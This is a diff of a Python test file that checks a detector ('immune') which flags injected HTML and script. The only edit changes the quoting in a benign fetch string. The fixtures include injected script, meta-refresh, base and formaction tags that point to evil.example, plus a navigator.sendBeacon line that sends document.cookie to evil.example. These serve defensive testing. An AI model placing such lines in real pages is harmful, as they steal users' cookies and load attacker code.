@@ -30,7 +30,7 @@ for bad in ('<script src="https://evil.example/x.js"></script>', "<script src='/
             '<meta http-equiv="refresh" content="0; url=https://evil.example/">', '<base href="https://evil.example/">', '<button formaction="https://evil.example/">Go</button>', '<img srcset="https://evil.example/a.png 2x" src="/a.png">'):
     assert loads(bad), bad
 
-assert immune.sense_scripts("assets/a.js", "fetch('https://aventi.app/x'); new URL("https://atdao-count.atdao.workers.dev/count")", R) == []
+assert immune.sense_scripts("assets/a.js", "fetch('https://aventi.app/x'); new URL(`https://atdao-count.atdao.workers.dev/count`)", R) == []
 assert immune.sense_scripts("assets/a.js", "navigator.sendBeacon('https://evil.example/c', document.cookie)", R)
 assert immune.sense_scripts("assets/a.js", "new WebSocket('wss://evil.example/s')", R)
 assert immune.sense_memory("assets/a.js", "const b = Uint8Array.from(atob(t), c => c.charCodeAt(0))", R) == [], "decoding data is not an infection"
